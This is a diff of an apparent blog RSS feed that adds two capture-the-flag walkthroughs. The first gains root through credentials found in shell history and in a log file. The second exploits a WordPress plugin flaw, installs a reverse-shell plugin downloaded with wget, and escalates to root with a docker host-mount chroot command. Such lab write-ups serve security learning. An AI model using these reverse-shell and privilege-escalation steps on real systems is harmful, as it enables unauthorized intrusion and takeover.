+<p>Initial access was successfully obtained as <strong>george</strong>.</p>
+<hr>
+<p>After obtaining a shell I performed local enumeration.</p>
+<h3 id="current-user">Current User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george
+</span></span></code></pre></div><h3 id="sudo-permissions">Sudo Permissions</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>George had no useful sudo permissions.</p>
+<p><img alt="George Sudo" loading="lazy" src="/images/hsm/casino/sudo_george.png"></p>
+<p>The user&rsquo;s shell history was readable.</p>
+<p>Inspecting <code>.bash_history</code> revealed credentials belonging to <strong>david</strong>.</p>
+<p><img alt="George History" loading="lazy" src="/images/hsm/casino/george_hist.png"></p>
+<p>Switching users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su david
+</span></span></code></pre></div><p><img alt="su david" loading="lazy" src="/images/hsm/casino/su_david.png"></p>
+<p>I also noticed references to MySQL commands inside the history, but the MySQL client was not installed on the container.</p>
+<p><img alt="No MySQL" loading="lazy" src="/images/hsm/casino/no_mysql.png"></p>
+<p>Checking sudo again showed no privileges.</p>
+<p><img alt="David Sudo" loading="lazy" src="/images/hsm/casino/sudo_david.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="reading-log-files">Reading Log Files</h3>
+<p>Although <strong>david</strong> had no sudo rights, he belonged to the <strong>adm</strong> group.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>Membership in this group allows reading various system log files.</p>
+<p><img alt="adm Group" loading="lazy" src="/images/hsm/casino/adm_group.png"></p>
+<p>While reviewing the logs, I found the root password stored inside <code>provisioning.log</code>.</p>
+<p><img alt="Root Password" loading="lazy" src="/images/hsm/casino/found_root_password.png"></p>
+<p>Using the recovered password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p><img alt="Root Shell" loading="lazy" src="/images/hsm/casino/su_root.png"></p>
+<hr>
+<h2 id="root">Root</h2>
+<p>After switching to the root account I verified my privileges.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>uid=0(root) gid=0(root) groups=0(root)
+</span></span></code></pre></div><p>Navigating to <code>/root</code> revealed the final flag.</p>
+<p><img alt="Root Flag" loading="lazy" src="/images/hsm/casino/root_flag.png"></p>
+<p>The machine was successfully compromised.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george : SSH Private Key
+</span></span><span style="display:flex;"><span>david  : DavidPass2026!#
+</span></span><span style="display:flex;"><span>root   : R3s0rt_Sup3r_S3cr3t_R00t_2026!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{r3s0rt_w1f1_c0mpete_syst3m_pwn3d!}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>JavaScript Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Source Map Disclosure (.map Exposure)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Information Disclosure (Hidden Room Verification API)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Broken Authentication / Insecure Guest Verification
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Server-Side Template Injection (SSTI)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Remote Code Execution (RCE)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (George&#39;s SSH Private Key)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SSH Access (Port 2222)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Credential Exposure (.bash_history)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Lateral Movement (george → david)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Insecure Group Membership (adm)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (Root Password in provisioning.log)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation (su root)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection">PayloadsAllTheThings – Server-Side Template Injection</a></li>
+<li><a href="https://portswigger.net/web-security/server-side-template-injection">PortSwigger – Server-Side Template Injection</a></li>
+<li><a href="https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html">HackTricks – Server-Side Template Injection</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Dark - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/dark/</link>
       <pubDate>Sat, 25 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/dark/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.74.40&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.1.113.43&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by exploiting an unauthenticated WordPress privilege escalation vulnerability (CVE-2026-23550), and escalate privileges to root through Docker group membership.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hsm/dark/vm.png&#34; alt=&#34;Machine Information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;p&gt;The first step was identifying the exposed services running on the target.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.1.113.43 -- -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache 2.4.52
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;                 WordPress 6.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Dark machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.200.74.40</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.1.113.43</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by exploiting an unauthenticated WordPress privilege escalation vulnerability (CVE-2026-23550), and escalate privileges to root through Docker group membership.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/dark/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<p>The first step was identifying the exposed services running on the target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.113.43 -- -A -oN nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache 2.4.52
+</span></span><span style="display:flex;"><span>                 WordPress 6.0
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li><strong>SSH</strong> on port <strong>22</strong></li>
+<li><strong>Apache HTTP Server</strong> on port <strong>80</strong> hosting a <strong>WordPress 6.0</strong> website</li>
+</ul>
+<p>With such a small attack surface, the next step was to enumerate the web application.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to the website presented a very simple WordPress page containing only a quote.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hsm/dark/http.png"></p>
+<p>Nothing interesting was exposed on the homepage, and reviewing the page source did not reveal any hidden comments, JavaScript files, or credentials.</p>
+<hr>
+<h3 id="robotstxt">robots.txt</h3>
+<p>Checking <code>robots.txt</code> revealed the standard WordPress administrative paths.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Disallow: /wp-admin/
+</span></span><span style="display:flex;"><span>Allow: /wp-admin/admin-ajax.php
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Sitemap: http://10.1.113.43/wp-sitemap.xml
+</span></span></code></pre></div><p><img alt="robots.txt" loading="lazy" src="/images/hsm/dark/robots.png"></p>
+<hr>
+<h3 id="wordpress-login-page">WordPress Login Page</h3>
+<p>The WordPress login page was available at <code>/wp-admin</code>.</p>
+<p>To determine whether the common <code>admin</code> username existed, I submitted a login request using a dummy password. WordPress responded with an <strong>Unknown username</strong> error, confirming that no account named <code>admin</code> existed.</p>
+<p><img alt="Invalid Username" loading="lazy" src="/images/hsm/dark/admin_no.png"></p>
+<p>Since the login page did not disclose a valid username, I continued enumerating the application instead of attempting further guesses.</p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Before running WPScan, I performed some basic directory enumeration.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>gobuster dir <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.1.113.43 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt
+</span></span></code></pre></div><p>While enumerating the site, I visited the default WordPress post located at:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.1.113.43/hello-world
+</span></span></code></pre></div><p>The author information exposed the administrator username:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>streetcoderadmin
+</span></span></code></pre></div><p><img alt="Administrator Username" loading="lazy" src="/images/hsm/dark/admin_name.png"></p>
+<p>Having the administrator username would become useful if authentication was ever required.</p>
+<hr>
+<h3 id="wordpress-enumeration">WordPress Enumeration</h3>
+<p>Since the target was running WordPress, I used <strong>WPScan</strong> to enumerate installed plugins and identify any publicly known vulnerabilities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wpscan <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --url http://10.1.113.43/ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --api-token <span style="color:#f92672">[</span>TOKEN<span style="color:#f92672">]</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -e p <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --plugins-detection mixed
+</span></span></code></pre></div><p>WPScan detected the <strong>Modular Connector</strong> plugin and reported two known vulnerabilities affecting the installed version.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Plugin: Modular Connector
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>CVE-2026-23550
+</span></span><span style="display:flex;"><span>Unauthenticated Privilege Escalation
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>CVE-2026-3903
+</span></span><span style="display:flex;"><span>Cross-Site Request Forgery (CSRF)
+</span></span></code></pre></div><p><img alt="Detected Vulnerabilities" loading="lazy" src="/images/hsm/dark/two_cve.png"></p>
+<p>The most critical finding was <strong>CVE-2026-23550</strong>, an unauthenticated privilege escalation vulnerability that allows an attacker to obtain administrative access without valid credentials.</p>
+<p>WPScan linked to the following advisory, which includes a proof of concept:</p>
+<ul>
+<li><a href="https://wpscan.com/vulnerability/3ccaa0fd-b11c-4f9f-bab5-644a53b11035/">https://wpscan.com/vulnerability/3ccaa0fd-b11c-4f9f-bab5-644a53b11035/</a></li>
+</ul>
+<p>The advisory described the vulnerable endpoint:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/api/modular-connector/login/d?origin=mo&amp;type=c
+</span></span></code></pre></div><p>After adapting the request to the target, I was successfully authenticated as the WordPress administrator without knowing the account password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: streetcoderadmin
+</span></span></code></pre></div><p><img alt="WordPress Dashboard" loading="lazy" src="/images/hsm/dark/log.png"></p>
+<p>With administrator access to the WordPress dashboard, the next objective was achieving remote code execution.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="plugin-upload">Plugin Upload</h3>
+<p>Now that I had administrator privileges, the obvious goal was remote code execution.</p>
+<p>My first idea was to modify the active theme through the built-in Theme Editor. However, every modification was sanitized when saving the file, preventing code execution.</p>
+<p>Instead, I decided to upload a malicious plugin.</p>
+<p>The first plugin I found was:</p>
+<pre tabindex="0"><code>https://github.com/4m3rr0r/Reverse-Shell-WordPress-Plugin
+</code></pre><p><img alt="Plugin1 " loading="lazy" src="/images/hsm/dark/fir_plg.png"></p>
+<p>However, uploading it failed with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>The uploaded file exceeds the upload_max_filesize directive in php.ini.
+</span></span></code></pre></div><p>Since the plugin archive was too large, I searched for a smaller alternative.</p>
+<p>The next plugin I found was:</p>
+<pre tabindex="0"><code>https://github.com/Bhanunamikaze/Wordpress_ReverseShell
+</code></pre><p><img alt="Plugin2 " loading="lazy" src="/images/hsm/dark/sec_plg.png"></p>
+<p>I downloaded the PHP file and created my own ZIP archive.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget https://github.com/bhanunamikaze/Wordpress_ReverseShell/raw/main/system-health-monitor.php
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>mkdir system-health-monitor
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>cp system-health-monitor.php system-health-monitor/
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>zip -r system-health-monitor.zip system-health-monitor/
+</span></span></code></pre></div><p>The upload completed successfully.</p>
+<p>After activation, a new <strong>Health Monitor</strong> menu appeared inside the WordPress dashboard.</p>
+<p>The plugin only required specifying:</p>
+<ul>
+<li>Attacker IP</li>
+<li>Listening Port</li>
+<li>Connection Method</li>
+</ul>
+<p><img alt="Health Plugin" loading="lazy" src="/images/hsm/dark/sec_explain.png"></p>
+<p>Once configured, it immediately connected back to my listener.</p>
+<p><img alt="Reverse Shell" loading="lazy" src="/images/hsm/dark/rev_shell.png"></p>
+<p>I stabilized the shell with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>script -q /dev/null
+</span></span><span style="display:flex;"><span>bash -i
+</span></span></code></pre></div><p><img alt="Machine Information" loading="lazy" src="/images/hsm/dark/stable.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="docker-group">Docker Group</h3>
+<p>After obtaining a shell, the first step was checking the current user&rsquo;s group memberships.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>groups
+</span></span></code></pre></div><p>The output showed that the <code>www-data</code> user was a member of the <strong>docker</strong> group.</p>
+<p><img alt="Groups" loading="lazy" src="/images/hsm/dark/groups.png"></p>
+<p>Membership in the Docker group grants the ability to create and manage containers. Since Docker containers can be started with the host filesystem mounted, this permission can be abused to access the host system with root privileges.</p>
+<p>This provided a direct path to privilege escalation.</p>
+<hr>
+<h3 id="root-via-docker">Root via Docker</h3>
+<p>I launched an Alpine container while mounting the host root filesystem.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>docker run -v /:/mnt --rm -it alpine chroot /mnt /bin/sh
+</span></span></code></pre></div><p>The command immediately dropped me into a root shell on the host system.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hsm/dark/docker_root.png"></p>
+<p>From there I located user flag</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -name user.txt 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="User flag" loading="lazy" src="/images/hsm/dark/user_flag.png"></p>
+<hr>
+<h2 id="post-exploitation-cleanup">Post-Exploitation Cleanup</h2>
+<p>After completing the exploitation process and collecting the required information, I removed the files and plugins used during testing to clean up the artifacts created during the assessment.</p>
+<p>I navigated to the WordPress plugins directory and reviewed the installed plugins.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cd /var/www/172_16_1_84_/public/wp-content/plugins
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ls -la
+</span></span></code></pre></div><p><img alt="Cleanup" loading="lazy" src="/images/hsm/dark/clean.png"></p>
+<p>The reverse shell plugin used during exploitation was removed to prevent leaving unnecessary artifacts on the target system.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>WordPress Administrator
+</span></span><span style="display:flex;"><span>-----------------------
+</span></span><span style="display:flex;"><span>Username: streetcoderadmin
+</span></span><span style="display:flex;"><span>Password: Obtained via CVE-2026-23550
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{w0redPress-2026-23550}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{docker-is-fun-0385}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
